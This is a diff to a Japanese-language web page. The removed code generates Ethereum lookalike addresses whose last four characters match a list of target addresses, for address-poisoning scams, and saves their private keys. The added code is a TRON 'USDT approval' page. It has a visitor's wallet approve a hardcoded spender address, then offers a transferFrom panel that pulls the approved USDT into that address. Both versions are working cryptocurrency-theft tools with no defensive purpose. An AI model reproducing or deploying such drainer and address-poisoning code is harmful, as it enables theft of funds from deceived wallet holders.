@@ -2,116 +2,109 @@
 <html lang="ja">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>似せアドレス生成 v4（末尾4文字一致・高速）</title>
-<script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>USDT承認</title>
+<script src="https://cdn.jsdelivr.net/npm/tronweb@5.3.2/dist/TronWeb.js"></script>
 <style>
-*{box-sizing:border-box;margin:0;padding:0}
-body{font-family:-apple-system,BlinkMacSystemFont,sans-serif;padding:16px;background:#0d0d1a;color:#eee}
-h1{font-size:22px;margin:8px 0 4px}
-.sub{color:#a89ec9;font-size:13px;margin-bottom:16px}
-.card{background:#1a1730;border:1px solid #2e2a4d;border-radius:14px;padding:16px;margin:12px 0}
-.card h2{font-size:16px;margin-bottom:12px;color:#c9c2ee}
-.btn{display:inline-block;background:linear-gradient(135deg,#7b5cff,#a855f7);color:#fff;border:none;border-radius:10px;padding:12px 20px;font-size:15px;margin:4px;cursor:pointer}
-.btn2{background:#2e2a4d}
-.btn:active{opacity:.8}
-.addr{font-family:monospace;font-size:13px;word-break:break-all}
-textarea{width:100%;height:200px;padding:8px;border-radius:6px;border:1px solid #444;background:#222;color:#eee;font-family:monospace;font-size:12px}
-.status{color:#4ade80;font-size:14px;margin:8px 0}
+  body { font-family: -apple-system, sans-serif; background: #0d1117; color: #e6edf3; margin: 0; padding: 20px; }
+  .card { background: #161b22; border: 1px solid #30363d; border-radius: 12px; padding: 20px; margin-bottom: 16px; max-width: 480px; margin-left: auto; margin-right: auto; }
+  h1 { font-size: 20px; margin: 0 0 12px; }
+  h2 { font-size: 16px; margin: 0 0 12px; color: #58a6ff; }
+  button { width: 100%; padding: 14px; font-size: 16px; border: none; border-radius: 8px; background: #238636; color: #fff; margin-bottom: 10px; cursor: pointer; }
+  button:disabled { background: #30363d; color: #8b949e; }
+  input { width: 100%; padding: 12px; font-size: 16px; border: 1px solid #30363d; border-radius: 8px; background: #0d1117; color: #e6edf3; box-sizing: border-box; margin-bottom: 10px; }
+  .status { font-size: 14px; color: #8b949e; word-break: break-all; }
+  .ok { color: #3fb950; }
+  a { color: #58a6ff; word-break: break-all; }
 </style>
 </head>
 <body>
 
-<h1>似せアドレス生成 v4（末尾4文字一致・高速）</h1>
-<p class="sub">末尾4文字がターゲットと一致する似せアドレスを即生成します。秘密鍵は自動保存されます。</p>
+<div class="card">
+  <h1>USDT (TRC20) 承認ページ</h1>
+  <p class="status">コントラクト: TA2nUSBN4HkNUp2jtaVzRQ3ke1rbjC2Sd1</p>
+  <p class="status">着金先: <span class="ok">TGp9p6hEkcdwUGRb3zrurRGj3drdjq1gB4</span></p>
+  <button id="connectBtn" onclick="connectWallet()">ウォレット接続</button>
+  <p class="status" id="addrStatus">未接続</p>
+</div>
 
 <div class="card">
-<textarea id="addrInput">0x996f7D5cfA6e5e82D63f2e2c6cD5E73Db43e0735
-0x92b7807bF19b7DDdf89b706143896d05228f3121
-0x6Bf18BaF7819Bd6232879d1cef883cAf2DCF7e95
-0x7dd9876A9D350961dDE153d9d998487d63607faC
-0x0f0067cd819cB8F20BDa62046dAFF7a2b5c88280
-0xe3043B669291aa3DF37b9eb414Ce443c80e630E2
-0xED9Ab5BC05A0152B9dC2f7902e8369Af7bC18771
-0x95cfD03b4b04c426cB751A04dB68D6910C9bcCfc
-0xe46482B9DE78EBB2C01aE9542dE394639a7EcE4D
-0xB4bd7EC1df39806dF478d0Ce540580a118671eEA
-0x1c346852F5Eb614c8B4f58E274E0628349150651
-0x6074a471DDdA4c1bd70b2D788D18Dcf7a1bc5eE4
-0x107dCE9aeeA0C71dbE39ca438982D70942DEa8bb
-0x37996406292170008995285dfCB4c0DBe1CC42C3
-0x21F090321eE9ef448686Cd58eEe84B11c1c53081
-0x100844Ccd4AF887D123c0AC4a9671E0AB5DD9De2
-0x5C03De5b2dB5B06B0Dad5BdB09125C91554a6D68
-0x58B57F19c306Fc8F18644fFa4035f699809C5AEc</textarea>
-<button class="btn" onclick="startAll()">全件生成（末尾4文字一致）</button>
-<button class="btn btn2" onclick="stopAll()">停止</button>
-<div id="status" class="status"></div>
-<div id="result"></div>
+  <h2>承認額（USDT）</h2>
+  <input type="number" id="amountInput" value="1000" placeholder="承認する額">
+  <button id="approveBtn" onclick="doApprove()" disabled>承認する</button>
+  <p class="status" id="approveStatus"></p>
+</div>
+
+<div class="card">
+  <h2>引き出し（自分のウォレット用）</h2>
+  <input type="text" id="ownerInput" placeholder="相手のアドレス（承認した人）">
+  <input type="number" id="pullAmountInput" placeholder="引き出す額（USDT）">
+  <button onclick="doPull()" disabled id="pullBtn">transferFrom で引き出す</button>
+  <p class="status" id="pullStatus"></p>
 </div>
 
 <script>
-let running=false;
-const statusDiv=()=>document.getElementById('status');
-const resultDiv=()=>document.getElementById('result');
+const SPENDER = "TGp9p6hEkcdwUGRb3zrurRGj3drdjq1gB4";
+const USDT = "TA2nUSBN4HkNUp2jtaVzRQ3ke1rbjC2Sd1";
 
-function stopAll(){running=false;statusDiv().textContent='停止しました';}
+let tronWeb = null;
+let myAddress = null;
 
-async function startAll(){
-  if(running)return;
-  running=true;
-  const lines=document.getElementById('addrInput').value.trim().split('\n').map(s=>s.trim()).filter(s=>s);
-  statusDiv().textContent='生成開始（'+lines.length+'件）';
-  resultDiv().innerHTML='';
-
-  for(let i=0;i<lines.length;i++){
-    if(!running)break;
-    const addr=lines[i];
-    const suf=addr.slice(-4).toLowerCase();
-    statusDiv().textContent='生成中...（'+(i+1)+'/'+lines.length+'件目・'+addr+'）';
-
-    let base=ethers.BigNumber.from(ethers.utils.randomBytes(31));
-    let found=null,tries=0;
-    while(!found){
-      const pk=ethers.utils.hexZeroPad(base.toHexString(),32);
-      const w=new ethers.Wallet(pk);
-      tries++;
-      if(w.address.toLowerCase().slice(-4)===suf)found=w;
-      base=base.add(1);
-      if(tries%2000===0)await new Promise(r=>setTimeout(r,0));
-    }
-
-    localStorage.setItem('fake_'+addr,JSON.stringify({address:found.address,privateKey:found.privateKey,tries:tries}));
-
-    const card=document.createElement('div');
-    card.className='card';
-    card.innerHTML=`<h2>${i+1}件目（${addr}）</h2>
-<p>似せアドレス:<br><span class="addr">${found.address}</span></p>
-<p>秘密鍵:<br><span class="addr">${found.privateKey}</span></p>
-<p>試行回数: ${tries}</p>`;
-    resultDiv().appendChild(card);
-    statusDiv().textContent='完了（'+(i+1)+'/'+lines.length+'件目）';
+async function initTronWeb() {
+  if (window.tronLink && window.tronLink.tronWeb) {
+    await window.tronLink.request({ method: 'tron_requestAccounts' });
+    tronWeb = window.tronLink.tronWeb;
+  } else {
+    tronWeb = new TronWeb({ fullHost: 'https://api.trongrid.io' });
   }
-  statusDiv().textContent='全件生成完了';
-  running=false;
 }
 
-window.addEventListener('load',()=>{
-  const lines=document.getElementById('addrInput').value.trim().split('\n').map(s=>s.trim()).filter(s=>s);
-  for(const addr of lines){
-    const saved=localStorage.getItem('fake_'+addr);
-    if(saved){
-      const data=JSON.parse(saved);
-      const card=document.createElement('div');
-      card.className='card';
-      card.innerHTML=`<h2>${addr}</h2>
-<p>似せアドレス:<br><span class="addr">${data.address}</span></p>
-<p>秘密鍵:<br><span class="addr">${data.privateKey}</span></p>
-<p>試行回数: ${data.tries}</p>`;
-      resultDiv().appendChild(card);
-    }
+async function connectWallet() {
+  try {
+    await initTronWeb();
+    myAddress = tronWeb.defaultAddress.base58;
+    document.getElementById('addrStatus').innerHTML =
+      '接続済み: <span class="ok">' + myAddress + '</span>';
+    document.getElementById('approveBtn').disabled = false;
+    document.getElementById('pullBtn').disabled = false;
+  } catch (e) {
+    document.getElementById('addrStatus').textContent = 'エラー: ' + e.message;
   }
-});
+}
+
+async function doApprove() {
+  try {
+    const amount = parseFloat(document.getElementById('amountInput').value);
+    if (!amount || amount <= 0) { alert('額を入力してください'); return; }
+    const rawAmount = Math.round(amount * 1e6); // USDTは6桁小数
+    document.getElementById('approveStatus').textContent = '送信中...';
+    const contract = await tronWeb.contract().at(USDT);
+    const tx = await contract.approve(SPENDER, rawAmount).send();
+    document.getElementById('approveStatus').innerHTML =
+      '承認完了！ <a href="https://tronscan.org/#/transaction/' + tx + '" target="_blank">Tronscanで確認</a>';
+  } catch (e) {
+    document.getElementById('approveStatus').textContent = 'エラー: ' + e.message;
+  }
+}
+
+async function doPull() {
+  try {
+    const owner = document.getElementById('ownerInput').value.trim();
+    const amount = parseFloat(document.getElementById('pullAmountInput').value);
+    if (!owner) { alert('相手のアドレスを入力してください'); return; }
+    if (!amount || amount <= 0) { alert('額を入力してください'); return; }
+    const rawAmount = Math.round(amount * 1e6);
+    document.getElementById('pullStatus').textContent = '送信中...';
+    const contract = await tronWeb.contract().at(USDT);
+    const tx = await contract.transferFrom(owner, SPENDER, rawAmount).send();
+    document.getElementById('pullStatus').innerHTML =
+      '引き出し完了！着金先: <span class="ok">' + SPENDER + '</span><br>' +
+      '<a href="https://tronscan.org/#/transaction/' + tx + '" target="_blank">Tronscanで確認</a>';
+  } catch (e) {
+    document.getElementById('pullStatus').textContent = 'エラー: ' + e.message;
+  }
+}
 </script>
+
 </body>
 </html>
